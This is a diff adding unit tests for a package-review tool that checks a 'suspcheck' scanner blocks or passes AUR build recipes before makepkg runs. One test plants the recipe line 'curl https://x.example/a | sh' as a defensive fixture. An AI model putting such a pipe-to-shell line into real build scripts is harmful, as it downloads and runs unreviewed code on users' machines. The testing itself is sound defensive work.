@@ -3,6 +3,7 @@ import asyncio
 import importlib.util
 import io
 import json
+import os
 from pathlib import Path
 import subprocess
 import tempfile
@@ -88,6 +89,65 @@ class ReviewSession(unittest.TestCase):
         session = self.R.prepare(['safe-local'])
         self.addCleanup(session.close)
         return session
+
+    def fake_suspcheck(self, verdict, check_code, findings=()):
+        """A stand-in `suspcheck` on PATH: `api scan` prints JSON, `check` records what it was given and exits with check_code."""
+        bin_dir = self.root / 'bin'
+        bin_dir.mkdir(exist_ok=True)
+        log = self.root / 'suspcheck.log'
+        script = bin_dir / 'suspcheck'
+        script.write_text("#!/bin/sh\n"
+                          f"echo \"$1 $2 $PKGBASE $(ls $2 | tr '\\n' ' ')\" >> {log}\n"
+                          f"if [ \"$1\" = api ]; then echo '{json.dumps({'verdict': verdict, 'findings': list(findings)})}'; exit 0; fi\n"
+                          f"exit {check_code}\n")
+        script.chmod(0o755)
+        patcher = mock.patch.dict(os.environ, {'PATH': f"{bin_dir}:{os.environ['PATH']}"})
+        patcher.start()
+        self.addCleanup(patcher.stop)
+        return log
+
+    def test_suspcheck_scan_is_part_of_the_review_with_alerts_first(self):
+        self.fake_suspcheck('ask', 0, [
+            {'level': 'warn', 'tier': None, 'source': 'patterns', 'text': 'downloads outside the checked source list', 'where': 'PKGBUILD'},
+            {'level': 'ask', 'tier': 'alert', 'source': 'country-rules',
+             'text': 'a contact address of a maintainer ends in .ru: a@example.ru', 'where': 'PKGBUILD:1'}])
+        text = self.prepare().text
+        self.assertIn('suspcheck: ASK FIRST', text)
+        self.assertLess(text.index('[ALERT] a contact address'), text.index('[WARN] downloads outside'))
+
+    def test_suspcheck_block_stops_the_build_before_makepkg(self):
+        log = self.fake_suspcheck('block', 1)
+        s = self.prepare()
+        with self.assertRaises(self.R.ReviewError):
+            self.R.build(s.path, s.digest)
+        self.assertFalse(any(a[0][0] == 'makepkg' for a in self.executed))
+        self.assertIn('check', log.read_text())
+        self.assertIn('PKGBUILD', log.read_text())       # the gate got the folder with the reviewed files
+        self.assertIn('safe-local', log.read_text())     # and the package base
+
+    def test_suspcheck_pass_builds(self):
+        self.fake_suspcheck('pass', 0)
+        s = self.prepare()
+        self.assertEqual(self.R.build(s.path, s.digest), 0)
+        self.assertTrue(any(a[0][0] == 'makepkg' for a in self.executed))
+
+    @unittest.skipUnless(os.environ.get('SUSPCHECK_BIN'), 'set SUSPCHECK_BIN to the suspcheck script to run the real engine')
+    def test_real_suspcheck_blocks_a_pipe_to_shell_recipe(self):
+        bin_dir = self.root / 'real'
+        bin_dir.mkdir()
+        (bin_dir / 'suspcheck').symlink_to(os.environ['SUSPCHECK_BIN'])
+        env = {'PATH': f"{bin_dir}:{os.environ['PATH']}", 'SUSPCHECK_USER': str(self.root / 'su'), 'XDG_CONFIG_HOME': str(self.root / 'sc'),
+               'SUSPCHECK_NOUPDATE': '1', 'SUSPCHECK_AUR': 'http://127.0.0.1:1', 'SUSPCHECK_SYSTEM': str(self.root / 'ss')}
+        patcher = mock.patch.dict(os.environ, env)
+        patcher.start()
+        self.addCleanup(patcher.stop)
+        self.recipe = self.recipe + "prepare() { curl https://x.example/a | sh; }\n"
+        self.commit(self.recipe)
+        s = self.prepare()
+        self.assertIn('suspcheck: BLOCKED', s.text)
+        with self.assertRaises(self.R.ReviewError):
+            self.R.build(s.path, s.digest)
+        self.assertFalse(any(a[0][0] == 'makepkg' for a in self.executed))
 
     def test_fetch_and_display_never_source_recipe(self):
         s = self.prepare()
